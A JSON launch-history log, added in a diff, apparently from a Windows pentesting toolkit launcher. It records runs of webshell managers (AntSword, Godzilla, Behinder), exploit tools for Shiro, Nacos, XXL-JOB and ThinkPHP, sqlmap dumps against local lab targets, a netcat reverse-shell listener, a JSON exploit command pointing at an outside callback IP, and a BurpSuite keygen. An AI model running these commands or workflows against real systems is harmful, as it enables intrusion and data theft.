@@ -1,0 +1,521 @@
+{
+  "version": 1,
+  "entries": [
+    {
+      "at": "2026-12-07T10:47:54.941Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-07T10:47:13.084Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-07T10:45:14.624Z",
+      "name": "哥斯拉特战版",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Godzilla/tz/哥斯拉特战版.jar"
+    },
+    {
+      "at": "2026-12-07T10:43:57.189Z",
+      "name": "哥斯拉",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Godzilla/godzilla.jar"
+    },
+    {
+      "at": "2026-12-07T10:04:20.855Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py"
+    },
+    {
+      "at": "2026-12-07T10:03:28.805Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/s?q=%E7%99%BE%E5%BA%A6&t=0"
+    },
+    {
+      "at": "2026-12-07T10:03:15.138Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/s?q=%E7%99%BE%E5%BA%A6&t=0"
+    },
+    {
+      "at": "2026-12-07T10:02:57.102Z",
+      "name": "火狐浏览器",
+      "kind": "shortcut",
+      "detail": "info/Firefox/Firefox/firefox/firefox.exe"
+    },
+    {
+      "at": "2026-12-07T10:02:50.340Z",
+      "name": "appmsg",
+      "kind": "java",
+      "detail": "java.exe -jar scan/appmsg.jar"
+    },
+    {
+      "at": "2026-12-07T10:02:43.805Z",
+      "name": "jadx",
+      "kind": "shortcut",
+      "detail": "scan/jadx/jadx-gui-1.5.6.exe"
+    },
+    {
+      "at": "2026-12-07T10:02:42.305Z",
+      "name": "jadx",
+      "kind": "shortcut",
+      "detail": "scan/jadx/jadx-gui-1.5.6.exe"
+    },
+    {
+      "at": "2026-12-07T09:56:31.076Z",
+      "name": "Proxifier",
+      "kind": "shortcut",
+      "detail": "Proxifier/Proxifier.exe"
+    },
+    {
+      "at": "2026-12-07T09:53:47.143Z",
+      "name": "DiskGenius",
+      "kind": "shortcut",
+      "detail": "DiskGenius.exe"
+    },
+    {
+      "at": "2026-12-07T09:53:37.649Z",
+      "name": "DiskGenius",
+      "kind": "shortcut",
+      "detail": "DiskGenius.exe"
+    },
+    {
+      "at": "2026-12-07T09:49:33.036Z",
+      "name": "APKDeepLens",
+      "kind": "python",
+      "detail": "python.exe scan/APKDeepLens-main/report_gen.py"
+    },
+    {
+      "at": "2026-12-07T09:48:48.589Z",
+      "name": "APKDeepLens",
+      "kind": "python",
+      "detail": "python.exe scan/APKDeepLens-main/report_gen.py"
+    },
+    {
+      "at": "2026-12-07T09:47:40.389Z",
+      "name": "APKDeepLens",
+      "kind": "python",
+      "detail": "python.exe scan/APKDeepLens-main/report_gen.py"
+    },
+    {
+      "at": "2026-12-07T09:44:37.177Z",
+      "name": "APKLeaks",
+      "kind": "python",
+      "detail": "python.exe scan/apkleaks-2.6.3/apkleaks.py"
+    },
+    {
+      "at": "2026-12-07T09:43:45.969Z",
+      "name": "APKLeaks",
+      "kind": "python",
+      "detail": "python.exe scan/apkleaks-2.6.3/apkleaks.py"
+    },
+    {
+      "at": "2026-12-07T09:35:24.189Z",
+      "name": "gtfobins",
+      "kind": "web",
+      "detail": "https://gtfobins.org/gtfobins/mysql"
+    },
+    {
+      "at": "2026-12-07T09:35:11.303Z",
+      "name": "gtfobins",
+      "kind": "web",
+      "detail": "https://gtfobins.org/gtfobins/mysql#python"
+    },
+    {
+      "at": "2026-12-07T09:33:38.513Z",
+      "name": "gtfobins",
+      "kind": "web",
+      "detail": "https://gtfobins.org/#python"
+    },
+    {
+      "at": "2026-12-07T09:03:47.965Z",
+      "name": "BurpSuite",
+      "kind": "java",
+      "detail": "java.exe -jar BurpSuite/BurpKeygenCN.jar"
+    },
+    {
+      "at": "2026-12-07T08:52:04.350Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-07T02:40:27.413Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/s?q=%E7%BD%91%E6%98%93&t=0"
+    },
+    {
+      "at": "2026-12-07T02:40:03.384Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/s?q=%E8%85%BE%E8%AE%AF&t="
+    },
+    {
+      "at": "2026-12-07T02:39:54.055Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/s?q=%E7%99%BE%E5%BA%A6&t="
+    },
+    {
+      "at": "2026-12-07T02:38:14.703Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/"
+    },
+    {
+      "at": "2026-12-07T02:38:01.423Z",
+      "name": "企查查",
+      "kind": "web",
+      "detail": "https://www.qcc.com/"
+    },
+    {
+      "at": "2026-12-07T02:37:30.670Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/"
+    },
+    {
+      "at": "2026-12-07T01:26:34.820Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-03T11:22:26.825Z",
+      "name": "JDumpSpider",
+      "kind": "java",
+      "detail": "java.exe -jar vul/JDumpSpiderGUI-1.0-SNAPSHOT-full.jar --gui"
+    },
+    {
+      "at": "2026-12-03T08:15:14.189Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-03T07:25:33.153Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-03T06:26:44.447Z",
+      "name": "Pyke-Shiro",
+      "kind": "java",
+      "detail": "java.exe -jar vul/shiro/shiro_attack2/Pyke-Shiro_0.3.jar"
+    },
+    {
+      "at": "2026-12-03T06:26:07.823Z",
+      "name": "Pyke-Shiro",
+      "kind": "java",
+      "detail": "java.exe -jar vul/shiro/shiro_attack2/Pyke-Shiro_0.3.jar"
+    },
+    {
+      "at": "2026-12-03T06:22:38.411Z",
+      "name": "Pyke-Shiro",
+      "kind": "java",
+      "detail": "java.exe -jar vul/shiro/shiro_attack2/Pyke-Shiro_0.3.jar"
+    },
+    {
+      "at": "2026-12-03T06:16:49.460Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-03T04:24:06.084Z",
+      "name": "XXL-JOB",
+      "kind": "java",
+      "detail": "java.exe -jar vul/XXL-JOB.jar"
+    },
+    {
+      "at": "2026-12-03T04:18:05.658Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-03T03:33:27.713Z",
+      "name": "火狐浏览器",
+      "kind": "shortcut",
+      "detail": "info/Firefox/Firefox/firefox/firefox.exe"
+    },
+    {
+      "at": "2026-12-03T03:17:07.041Z",
+      "name": "XXL-JOB",
+      "kind": "java",
+      "detail": "java.exe -jar vul/XXL-JOB.jar"
+    },
+    {
+      "at": "2026-12-03T03:08:18.269Z",
+      "name": "XXL-JOB",
+      "kind": "java",
+      "detail": "java.exe -jar vul/XXL-JOB.jar"
+    },
+    {
+      "at": "2026-12-03T02:55:22.495Z",
+      "name": "JsonExp",
+      "kind": "command",
+      "detail": "vul/JsonExp/JsonExp.exe -u http://192.168.110.150:34302/ -l 124.221.61.245"
+    },
+    {
+      "at": "2026-12-03T02:49:37.166Z",
+      "name": "Yakit",
+      "kind": "shortcut",
+      "detail": "C:\\Program Files (x86)\\yakit\\Yakit\\Yakit.exe"
+    },
+    {
+      "at": "2026-12-03T02:42:48.220Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-03T01:49:46.683Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-03T01:39:37.996Z",
+      "name": "冰蝎4",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Behinder4/Behinder.jar"
+    },
+    {
+      "at": "2026-12-03T01:22:46.138Z",
+      "name": "BurpSuite",
+      "kind": "java",
+      "detail": "java.exe -jar C:\\Users\\23169\\Desktop\\tools\\BurpSuite\\BurpKeygenCN.jar"
+    },
+    {
+      "at": "2026-12-03T01:20:29.229Z",
+      "name": "BurpSuite",
+      "kind": "java",
+      "detail": "java.exe -jar C:\\Users\\23169\\Desktop\\tools\\BurpSuite\\BurpKeygenCN.jar"
+    },
+    {
+      "at": "2026-12-03T01:16:42.544Z",
+      "name": "Proxifier",
+      "kind": "shortcut",
+      "detail": "Proxifier/Proxifier.exe"
+    },
+    {
+      "at": "2026-12-03T01:16:22.560Z",
+      "name": "Proxifier",
+      "kind": "shortcut",
+      "detail": "Proxifier/Proxifier.exe"
+    },
+    {
+      "at": "2026-12-03T01:09:50.444Z",
+      "name": "冰蝎4",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Behinder4/Behinder.jar"
+    },
+    {
+      "at": "2026-12-02T14:09:47.658Z",
+      "name": "冰蝎4",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Behinder4/Behinder.jar"
+    },
+    {
+      "at": "2026-12-02T14:09:39.274Z",
+      "name": "冰蝎4",
+      "kind": "java",
+      "detail": "java.exe -jar webs/Behinder4/Behinder.jar"
+    },
+    {
+      "at": "2026-12-02T14:08:19.010Z",
+      "name": "XXL-JOB",
+      "kind": "java",
+      "detail": "java.exe -jar vul/XXL-JOB.jar"
+    },
+    {
+      "at": "2026-12-02T14:07:50.330Z",
+      "name": "11",
+      "kind": "java",
+      "detail": "java.exe -jar vul/XXL-JOB.jar"
+    },
+    {
+      "at": "2026-12-02T14:06:26.488Z",
+      "name": "nacos-exploit",
+      "kind": "java",
+      "detail": "java.exe -jar vul/nacos-exploit-3.0.5-jar-with-dependencies.jar"
+    },
+    {
+      "at": "2026-12-02T14:06:12.544Z",
+      "name": "nacos-exploit",
+      "kind": "java",
+      "detail": "java.exe -jar vul/nacos-exploit-3.0.5-jar-with-dependencies.jar"
+    },
+    {
+      "at": "2026-12-02T13:50:42.953Z",
+      "name": "AppInfoScanner",
+      "kind": "python",
+      "detail": "python.exe scan/AppInfoScanner/app.py android  -i C:\\Users\\23169\\Desktop\\tools\\106_6ae5822517ed62bb4ee702b6d6df90dc.apk"
+    },
+    {
+      "at": "2026-12-02T13:32:00.479Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-02T13:21:12.355Z",
+      "name": "AppInfoScanner",
+      "kind": "python",
+      "detail": "python.exe scan/AppInfoScanner/app.py android  -i C:\\Users\\23169\\Desktop\\tools\\106_6ae5822517ed62bb4ee702b6d6df90dc.apk"
+    },
+    {
+      "at": "2026-12-02T13:17:21.135Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -batch  --dbs  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T12:37:27.072Z",
+      "name": "Python-dsstore",
+      "kind": "python",
+      "detail": "python.exe Python-dsstore/main.py \"C:\\Users\\23169\\Desktop\\tools\\DS_Store (1)\""
+    },
+    {
+      "at": "2026-12-02T12:31:51.722Z",
+      "name": "010Editor",
+      "kind": "shortcut",
+      "detail": "010Editor/010Editor.exe"
+    },
+    {
+      "at": "2026-12-02T12:09:12.203Z",
+      "name": "JsonExp",
+      "kind": "command",
+      "detail": "vul/JsonExp/JsonExp.exe -u http://192.168.110.150:34276/ -l 124.221.61.245"
+    },
+    {
+      "at": "2026-12-02T11:38:28.935Z",
+      "name": "netcat",
+      "kind": "command",
+      "detail": "nc/nc.exe -lvnp 8899"
+    },
+    {
+      "at": "2026-12-02T11:08:25.113Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-02T11:06:36.358Z",
+      "name": "Pyke-Shiro",
+      "kind": "java",
+      "detail": "java.exe -jar vul/shiro/shiro_attack2/Pyke-Shiro_0.3.jar"
+    },
+    {
+      "at": "2026-12-02T10:59:50.854Z",
+      "name": "无影",
+      "kind": "shortcut",
+      "detail": "vul/tscanplus/TscanPlus_Win_Amd64.exe"
+    },
+    {
+      "at": "2026-12-02T08:05:50.889Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-02T07:55:32.423Z",
+      "name": "中国蚁剑",
+      "kind": "shortcut",
+      "detail": "webs/AntSword/AntSword-Loader-v4.0.3-win32-x64/AntSword.exe"
+    },
+    {
+      "at": "2026-12-02T07:06:51.564Z",
+      "name": "GitHack",
+      "kind": "python",
+      "detail": "python.exe scan/GitHack/GitHack.py"
+    },
+    {
+      "at": "2026-12-02T06:30:45.462Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://127.0.0.1:8787/user/id?id=1 -batch  -T sessions --dump  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T06:30:26.808Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://localhost:277/Less-1/?id=1 -batch  -T sessions --dump  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T06:29:55.398Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://127.0.0.1:8787/user/id?id=1 -batch  --tables  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T06:29:41.901Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://localhost:277/Less-1/?id=1 -batch  --tables  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T06:29:09.936Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://127.0.0.1:8787/user/id?id=1 -batch  --dbs  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T04:38:11.746Z",
+      "name": "Pyke-Shiro",
+      "kind": "java",
+      "detail": "java.exe -jar vul/shiro/shiro_attack2/Pyke-Shiro_0.3.jar"
+    },
+    {
+      "at": "2026-12-02T04:36:43.655Z",
+      "name": "ThinkphpGUI",
+      "kind": "java",
+      "detail": "java.exe -jar vul/ThinkphpGUI.jar"
+    },
+    {
+      "at": "2026-12-02T04:36:24.235Z",
+      "name": "ThinkphpGUI",
+      "kind": "java",
+      "detail": "java.exe -jar vul/ThinkphpGUI.jar"
+    },
+    {
+      "at": "2026-12-02T03:54:05.564Z",
+      "name": "sqlmap",
+      "kind": "python",
+      "detail": "python.exe vul/sqlmap/sqlmap.py -u http://127.0.0.1:8787/user/id?id=2 -batch  --dbs  --output-dir=out"
+    },
+    {
+      "at": "2026-12-02T01:44:23.473Z",
+      "name": "站长之家",
+      "kind": "web",
+      "detail": "https://tool.chinaz.com/dns/"
+    },
+    {
+      "at": "2026-12-02T01:27:21.661Z",
+      "name": "netcat",
+      "kind": "command",
+      "detail": "nc/nc.exe -lvnp 8899"
+    },
+    {
+      "at": "2026-12-02T01:26:48.234Z",
+      "name": "appmsg",
+      "kind": "java",
+      "detail": "java.exe -jar scan/appmsg.jar"
+    },
+    {
+      "at": "2026-12-02T01:26:32.650Z",
+      "name": "爱企查",
+      "kind": "web",
+      "detail": "https://aiqicha.baidu.com/"
+    }
+  ]
+}
